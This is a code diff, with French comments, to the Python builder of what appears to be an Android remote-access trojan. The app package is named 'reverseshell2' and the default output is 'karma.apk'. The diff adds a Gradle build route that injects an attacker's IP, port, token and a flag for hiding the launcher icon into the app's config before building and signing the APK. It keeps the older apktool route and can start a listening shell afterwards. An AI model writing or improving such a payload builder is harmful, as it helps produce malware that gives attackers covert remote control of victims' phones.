@@ -11,6 +11,8 @@ import pathlib
 import platform
 import re
 from subprocess import PIPE, run
+import subprocess
+import shutil
 import socket
 import threading
 import itertools
@@ -352,51 +354,203 @@ def connection_checker(socket,queue):
     return conn,addr
 
 
-def build(ip,port,output,ngrok=False,ng=None,icon=None):
-    editor = "Compiled_apk"+direc+"smali"+direc+"com"+direc+"example"+direc+"reverseshell2"+direc+"config.smali"
+def _project_root():
+    return os.path.dirname(os.path.abspath(__file__))
+
+
+def _escape_java_string(value):
+    """Echappe une chaine pour l'inserer dans un litteral Java entre guillemets."""
+    return str(value).replace("\\", "\\\\").replace('"', '\\"')
+
+
+def _patch_config_java(config_path, ip, port, icon, token=None):
+    """Met a jour IP/port/icon (et TOKEN si fourni) dans config.java."""
+    with open(config_path, "r", encoding="utf-8") as f:
+        src = f.read()
+    new_src, n_ip = re.subn(r'(public\s+static\s+String\s+IP\s*=\s*)"[^"]*"',
+                            lambda m: m.group(1) + '"' + _escape_java_string(ip) + '"', src, count=1)
+    new_src, n_port = re.subn(r'(public\s+static\s+String\s+port\s*=\s*)"[^"]*"',
+                              lambda m: m.group(1) + '"' + _escape_java_string(port) + '"', new_src, count=1)
+    new_src, n_icon = re.subn(r'(public\s+static\s+boolean\s+icon\s*=\s*)(true|false)',
+                              lambda m: m.group(1) + ("true" if icon else "false"), new_src, count=1)
+    n_tok = 0
+    if token is not None:
+        new_src, n_tok = re.subn(r'(public\s+static\s+String\s+TOKEN\s*=\s*)"[^"]*"',
+                                 lambda m: m.group(1) + '"' + _escape_java_string(token) + '"', new_src, count=1)
+    if n_ip != 1 or n_port != 1 or n_icon != 1 or (token is not None and n_tok != 1):
+        raise RuntimeError(f"config.java: champs introuvables (IP={n_ip}, port={n_port}, icon={n_icon}, TOKEN={n_tok})")
+    with open(config_path, "w", encoding="utf-8") as f:
+        f.write(new_src)
+
+
+def _find_android_sdk():
+    """Cherche le SDK Android (ANDROID_HOME, emplacements standards)."""
+    candidates = [
+        os.environ.get("ANDROID_HOME"),
+        os.environ.get("ANDROID_SDK_ROOT"),
+        os.path.join(os.path.expanduser("~"), "AppData", "Local", "Android", "Sdk"),
+        "C:\\android-sdk",
+        os.path.join(os.path.expanduser("~"), "Android", "Sdk"),
+    ]
+    for c in candidates:
+        if c and os.path.isdir(os.path.join(c, "platforms")):
+            return c
+    return None
+
+
+def _build_with_gradle(ip, port, output, icon=None, token=None):
+    """Compile Android_Code avec Gradle (aucun Compiled_apk requis)."""
+    root = _project_root()
+    android_dir = os.path.join(root, "Android_Code")
+    config_path = os.path.join(android_dir, "app", "src", "main", "java",
+                               "com", "example", "reverseshell2", "config.java")
+    if not os.path.isfile(config_path):
+        print(stdOutput("error") + "\033[1mAndroid_Code introuvable: " + config_path + "\033[0m")
+        return False
+
+    with open(config_path, "r", encoding="utf-8") as f:
+        original_config = f.read()
+
+    local_props_path = os.path.join(android_dir, "local.properties")
+    created_local_props = False
     try:
-        file = open(editor,"r").readlines()
+        _patch_config_java(config_path, ip, port, icon, token)
+        env = os.environ.copy()
+        sdk = _find_android_sdk()
+        if sdk:
+            env["ANDROID_HOME"] = sdk
+            env["ANDROID_SDK_ROOT"] = sdk
+            if not os.path.isfile(local_props_path):
+                with open(local_props_path, "w", encoding="utf-8") as f:
+                    f.write("sdk.dir=" + sdk.replace("\\", "/") + "\n")
+                created_local_props = True
+        else:
+            print(stdOutput("warning") + "\033[1mSDK Android non detecte (ANDROID_HOME/ANDROID_SDK_ROOT). "
+                  "Gradle utilisera local.properties ou Android Studio.\033[0m")
+
+        print(stdOutput("info") + "\033[0mConstruction de l'APK avec Gradle (Android_Code)...")
+        if platform.system() == "Windows":
+            gradlew = os.path.join(android_dir, "gradlew.bat")
+            cmd = ["cmd.exe", "/c", gradlew, "assembleDebug", "--no-daemon"]
+        else:
+            gradlew = os.path.join(android_dir, "gradlew")
+            cmd = ["/bin/sh", gradlew, "assembleDebug", "--no-daemon"]
+            try:
+                os.chmod(gradlew, 0o755)
+            except Exception:
+                pass
+        if not os.path.isfile(gradlew):
+            print(stdOutput("error") + "\033[1mgradlew introuvable dans Android_Code\033[0m")
+            return False
+
+        try:
+            proc = subprocess.run(cmd, cwd=android_dir, env=env)
+        except Exception as e:
+            print(stdOutput("error") + f"\033[1mEchec lancement Gradle: {e}\033[0m")
+            return False
+        if proc.returncode != 0:
+            print(stdOutput("error") + f"\033[1mBuild Gradle echoue (code {proc.returncode}). "
+                  "Verifiez que le SDK Android et JDK 17 sont installes.\033[0m")
+            return False
+
+        built_apk = os.path.join(android_dir, "app", "build", "outputs", "apk", "debug", "app-debug.apk")
+        if not os.path.isfile(built_apk):
+            print(stdOutput("error") + f"\033[1mAPK genere introuvable: {built_apk}\033[0m")
+            return False
+        out_path = output if output else "karma.apk"
+        out_path = os.path.abspath(out_path)
+        out_dir = os.path.dirname(out_path)
+        if out_dir and not os.path.isdir(out_dir):
+            os.makedirs(out_dir, exist_ok=True)
+        shutil.copyfile(built_apk, out_path)
+        print(stdOutput("success") + "\033[1mAPK compile et signe (debug) dans \033[1m\033[32m"
+              + out_path + "\033[0m")
+        return True
+    finally:
+        # Restaure config.java pour ne pas laisser le depot modifie
+        try:
+            with open(config_path, "w", encoding="utf-8") as f:
+                f.write(original_config)
+        except Exception:
+            pass
+        if created_local_props:
+            try:
+                os.remove(local_props_path)
+            except Exception:
+                pass
+
+
+def _build_with_compiled_apk(ip, port, output, ngrok=False, ng=None, icon=None):
+    """Ancienne methode : patch config.smali puis rebuild via apktool (necessite Compiled_apk)."""
+    editor = os.path.join(_project_root(), "Compiled_apk", "smali", "com", "example",
+                          "reverseshell2", "config.smali")
+    try:
+        with open(editor, "r") as f:
+            file = f.readlines()
         #Very much uncertaninity but cant think any other way to do it xD
-        file[18]=file[18][:21]+"\""+ip+"\""+"\n"
-        file[23]=file[23][:21]+"\""+port+"\""+"\n"
-        file[28]=file[28][:15]+" 0x0"+"\n" if icon else file[28][:15]+" 0x1"+"\n"
-        str_file="".join([str(elem) for elem in file])
-        open(editor,"w").write(str_file)
+        file[18] = file[18][:21] + "\"" + ip + "\"" + "\n"
+        file[23] = file[23][:21] + "\"" + port + "\"" + "\n"
+        file[28] = file[28][:15] + " 0x0" + "\n" if icon else file[28][:15] + " 0x1" + "\n"
+        str_file = "".join([str(elem) for elem in file])
+        with open(editor, "w") as f:
+            f.write(str_file)
     except Exception as e:
         print(e)
-        sys.exit()
+        return False
     java_version = execute("java -version")
-    if java_version.returncode: print(stdOutput("error")+"Java not installed or found");exit()
-    #version_no = re.search(pattern, java_version.stderr).groups()[0]
-    # if float(version_no) > 1.8: print(stdOutput("error")+"Java 8 is required, Java version found "+version_no);exit()
-    print(stdOutput("info")+"\033[0mGenerating APK")
+    if java_version.returncode:
+        print(stdOutput("error") + "Java not installed or found")
+        return False
+    print(stdOutput("info") + "\033[0mGenerating APK")
     outFileName = output if output else "karma.apk"
     que = queue.Queue()
-    t = threading.Thread(target=executeCMD,args=["java -jar Jar_utils/apktool.jar b Compiled_apk  -o "+outFileName,que],)
+    t = threading.Thread(target=executeCMD, args=["java -jar Jar_utils/apktool.jar b Compiled_apk  -o " + outFileName, que],)
     t.start()
     while t.is_alive(): animate("Building APK ")
     t.join()
     print(" ")
     resOut = que.get()
     if not resOut.returncode:
-        print(stdOutput("success")+"Successfully apk built in \033[1m\033[32m"+getpwd(outFileName)+"\033[0m")
-        print(stdOutput("info")+"\033[0mSigning the apk")
-        t = threading.Thread(target=executeCMD,args=["java -jar Jar_utils/sign.jar -a "+outFileName+" --overwrite",que],)
+        print(stdOutput("success") + "Successfully apk built in \033[1m\033[32m" + getpwd(outFileName) + "\033[0m")
+        print(stdOutput("info") + "\033[0mSigning the apk")
+        t = threading.Thread(target=executeCMD, args=["java -jar Jar_utils/sign.jar -a " + outFileName + " --overwrite", que],)
         t.start()
         while t.is_alive(): animate("Signing Apk ")
         t.join()
         print(" ")
         resOut = que.get()
         if not resOut.returncode:
-            print(stdOutput("success")+"Successfully signed the apk \033[1m\033[32m"+outFileName+"\033[0m")
-            if ngrok:
-                clear()
-                get_shell("0.0.0.0",8000) if not ng else get_shell("0.0.0.0",ng)
-            print(" ")
+            print(stdOutput("success") + "Successfully signed the apk \033[1m\033[32m" + outFileName + "\033[0m")
+            return True
         else:
-            print("\r"+resOut.stderr)
-            print(stdOutput("error")+"Signing Failed")
+            print("\r" + resOut.stderr)
+            print(stdOutput("error") + "Signing Failed")
+            return False
     else:
-        print("\r"+resOut.stderr)
-        print(stdOutput("error")+"Building Failed")
+        print("\r" + resOut.stderr)
+        print(stdOutput("error") + "Building Failed")
+        return False
+
+
+def build(ip, port, output, ngrok=False, ng=None, icon=None, token=None):
+    """Construit l'APK configure avec IP/port.
+
+    - Si Compiled_apk/smali/.../config.smali existe : ancienne methode apktool.
+    - Sinon : compilation directe du projet Android_Code avec Gradle
+      (IP/port/icon/token injectes dans config.java, restaure ensuite).
+    """
+    smali_config = os.path.join(_project_root(), "Compiled_apk", "smali", "com", "example",
+                                "reverseshell2", "config.smali")
+    if os.path.isfile(smali_config):
+        ok = _build_with_compiled_apk(ip, port, output, ngrok=ngrok, ng=ng, icon=icon)
+    else:
+        print(stdOutput("info") + "\033[0m\033[1mCompiled_apk absent : compilation via Android_Code/Gradle\033[0m")
+        ok = _build_with_gradle(ip, port, output, icon=icon, token=token)
+    if not ok:
+        return False
+    if ngrok:
+        clear()
+        get_shell("0.0.0.0", 8000) if not ng else get_shell("0.0.0.0", ng)
+    print(" ")
+    return True
 
